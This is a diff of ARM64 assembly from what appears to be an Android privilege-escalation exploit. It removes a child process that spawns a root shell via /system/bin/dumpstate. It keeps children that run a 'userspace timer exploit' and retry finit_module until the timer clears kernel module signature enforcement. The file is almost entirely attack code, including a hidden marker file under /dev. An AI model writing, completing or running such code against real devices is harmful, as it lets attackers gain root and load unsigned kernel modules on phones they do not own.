@@ -13,8 +13,6 @@
 libcxx_data:
 mutex_boot:
     .asciz "/dev/.mp_boot"
-dumpstate_path:
-    .asciz "/system/bin/dumpstate"
 env_path:
     .asciz "PATH=/system/bin:/vendor/bin:/system/xbin"
 vendor_mod_path:
@@ -120,33 +118,7 @@ ev_next:
     b ev_loop
 ev_done:
 
-    /* Child A: dumpstate-domain root shell (+ launcher). */
-    mov x0, #SIGCHLD
-    mov x1, xzr
-    mov x2, xzr
-    mov x3, xzr
-    mov x4, xzr
-    mov x8, #SYS_clone
-    svc 0
-    cbnz w0, after_root
-    sub sp, sp, #32
-    adr x0, dumpstate_path
-    str x0, [sp, #0]
-    str xzr, [sp, #8]
-    adr x0, env_path
-    str x0, [sp, #16]
-    str xzr, [sp, #24]
-    adr x0, dumpstate_path
-    add x1, sp, #0
-    add x2, sp, #16
-    mov x8, #SYS_execve
-    svc 0
-    mov x0, #1
-    mov x8, #SYS_exit
-    svc 0
-
-after_root:
-    /* Child B: transition to shell and run the userspace timer exploit. */
+    /* Child A: transition to shell and run the userspace timer exploit. */
     mov x0, #SIGCHLD
     mov x1, xzr
     mov x2, xzr
@@ -200,7 +172,7 @@ no_ctx:
     svc 0
 
 after_timer:
-    /* Child C: retry finit_module until the timer clears sig_enforce. */
+    /* Child B: retry finit_module until the timer clears sig_enforce. */
     mov x0, #SIGCHLD
     mov x1, xzr
     mov x2, xzr
